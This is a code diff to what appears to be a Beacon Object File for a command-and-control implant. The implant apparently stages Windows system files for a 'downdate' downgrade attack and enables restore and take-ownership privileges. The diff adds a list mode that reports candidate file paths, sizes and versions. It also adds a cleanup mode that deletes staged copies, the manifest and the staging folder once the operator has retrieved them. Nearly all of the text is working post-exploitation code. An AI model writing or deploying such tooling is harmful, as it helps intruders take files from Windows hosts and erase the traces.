@@ -90,6 +90,8 @@ DLLIMP DWORD WINAPI KERNEL32$GetFileSize(HANDLE, DWORD *);
 DLLIMP DWORD WINAPI KERNEL32$SetFilePointer(HANDLE, long, long *, DWORD);
 DLLIMP BOOL WINAPI KERNEL32$CopyFileA(LPCSTR, LPCSTR, BOOL);
 DLLIMP BOOL WINAPI KERNEL32$CreateDirectoryA(LPCSTR, void *);
+DLLIMP BOOL WINAPI KERNEL32$DeleteFileA(LPCSTR);
+DLLIMP BOOL WINAPI KERNEL32$RemoveDirectoryA(LPCSTR);
 DLLIMP DWORD WINAPI KERNEL32$GetFileAttributesA(LPCSTR);
 DLLIMP HANDLE WINAPI KERNEL32$FindFirstFileA(LPCSTR, WIN32_FIND_DATAA *);
 DLLIMP BOOL WINAPI KERNEL32$FindNextFileA(HANDLE, WIN32_FIND_DATAA *);
@@ -212,6 +214,8 @@ DLLIMP LONG WINAPI NTDLL$RtlGetVersion(OSVERSIONINFOW *);
 #define MAX_CANDS 32
 #define F_COL_FIND 512
 #define F_COL_ALL 1024
+#define F_COL_CLEANSTAGE 2048
+#define F_COL_LIST 4096
 
 #define uout(...) BeaconPrintf(CALLBACK_OUTPUT, __VA_ARGS__)
 
@@ -2320,9 +2324,59 @@ static void collect_scan_pf_root(const char *root_dir, const char *pattern, char
     KERNEL32$FindClose(h1);
 }
 
+/* Read-only size lookup for list/plan mode (never creates or modifies anything on disk). */
+static DWORD file_size_readonly(const char *path) {
+    HANDLE hf = KERNEL32$CreateFileA(path, GENERIC_READ, 7u /* share R/W/D */, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf == INVALID_HANDLE_VALUE) return 0;
+    DWORD sz = KERNEL32$GetFileSize(hf, NULL);
+    KERNEL32$CloseHandle(hf);
+    return sz == 0xFFFFFFFFu ? 0 : sz;
+}
+
 static int do_collect_strong(Pair *in_pairs, int in_count, int flags, const char *out_dir, const char *find_pat) {
     int find_mode = (flags & F_COL_FIND) != 0;
     int all_mode = (flags & F_COL_ALL) != 0;
+    int list_mode = (flags & F_COL_LIST) != 0;           /* F_COL_LIST: plan only, emit CANDIDATE lines, zero disk writes */
+    int clean_mode = (flags & F_COL_CLEANSTAGE) != 0;     /* F_COL_CLEANSTAGE: remove staged copies after operator verified downloads */
+
+    char clean_out[520];
+    dd_copy(clean_out, (out_dir && out_dir[0]) ? out_dir : "C:\\Users\\Public\\downdate-collect", sizeof(clean_out));
+
+    if (clean_mode) {
+        /* Safety hard-gate: never allow staging cleanup under C:\Windows (or bare drive root like C:). */
+        const char *s = clean_out;
+        char pfx[12];
+        dd_copy(pfx, "c:\\windows", sizeof(pfx));
+        int is_win = 1;
+        for (int k = 0; k < 10; k++) {
+            char c = s[k];
+            if (c >= 'A' && c <= 'Z') c = (char)(c - 'A' + 'a');
+            if (c != pfx[k]) { is_win = 0; break; }
+        }
+        int too_short = (dd_strlen(clean_out) < 4) ? 1 : 0;
+        if (is_win || too_short) {
+            uout("[-] REFUSED: refusing to clean non-staging/system directory: %s\n", clean_out);
+            return 0;
+        }
+        int delcnt = 0;
+        for (int i = 0; i < in_count; i++) {
+            const char *bn = basename_a(in_pairs[i].dst);
+            if (!bn[0]) continue;
+            char dpath[620];
+            dd_copy(dpath, clean_out, sizeof(dpath));
+            dd_append(dpath, "\\", sizeof(dpath));
+            dd_append(dpath, bn, sizeof(dpath));
+            if (KERNEL32$DeleteFileA(dpath)) delcnt++;
+        }
+        char mfile[620];
+        dd_copy(mfile, clean_out, sizeof(mfile));
+        dd_append(mfile, "\\manifest.tsv", sizeof(mfile));
+        KERNEL32$DeleteFileA(mfile);
+        BOOL dir_gone = KERNEL32$RemoveDirectoryA(clean_out);
+        uout("[+] Cleaned staging %s (%d file(s) removed, dir removed=%s)\n", clean_out, delcnt, dir_gone ? "yes" : "no (non-empty or absent)");
+        return 1;
+    }
+
     if (!find_mode && (in_count <= 0 || in_count > MAX_COLLECT)) {
         uout("[-] Collect needs 1..%d file specs (got %d)\n", MAX_COLLECT, in_count);
         return 0;
@@ -2334,13 +2388,16 @@ static int do_collect_strong(Pair *in_pairs, int in_count, int flags, const char
     enable_priv("SeRestorePrivilege");
     enable_priv("SeTakeOwnershipPrivilege");
 
-    char clean_out[520];
-    dd_copy(clean_out, (out_dir && out_dir[0]) ? out_dir : "C:\\Users\\Public\\downdate-collect", sizeof(clean_out));
-    ensure_dir("C:\\Users\\Public");
-    ensure_dir(clean_out);
+    if (!list_mode) {
+        ensure_dir("C:\\Users\\Public");
+        ensure_dir(clean_out);
+    }
 
-    BYTE *buf64k = (BYTE *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, 65536);
-    if (!buf64k) { uout("[-] OOM for 64KB copy buffer\n"); return 0; }
+    BYTE *buf64k = NULL;
+    if (!list_mode) {
+        buf64k = (BYTE *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, 65536);
+        if (!buf64k) { uout("[-] OOM for 64KB copy buffer\n"); return 0; }
+    }
 
     /* Build list of concrete source paths to collect (resolve short names + optional --all and --find). */
     char *srcs = (char *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, (size_t)MAX_COLLECT * 560);
@@ -2410,6 +2467,22 @@ static int do_collect_strong(Pair *in_pairs, int in_count, int flags, const char
                 KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, allc);
             }
         }
+    }
+
+    if (list_mode) {
+        /* List/plan mode: report resolved source paths, byte sizes and versions — copy NOTHING. */
+        for (int i = 0; i < ns; i++) {
+            const char *src = srcs + i * 560;
+            DWORD ms = 0, ls = 0;
+            char vs[40];
+            if (read_file_ver(src, &ms, &ls)) ver_str(ms, ls, vs, sizeof(vs)); else dd_copy(vs, "n/a", sizeof(vs));
+            DWORD sz = file_size_readonly(src);
+            uout("CANDIDATE\t%s\t%lu\t%s\n", src, (unsigned long)sz, vs);
+        }
+        uout("[*] LIST MODE: %d candidate file(s) resolved (0 bytes written, nothing staged).\n", ns);
+        KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, srcs);
+        KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, want_ver_name);
+        return 1;
     }
 
     int okc = 0;
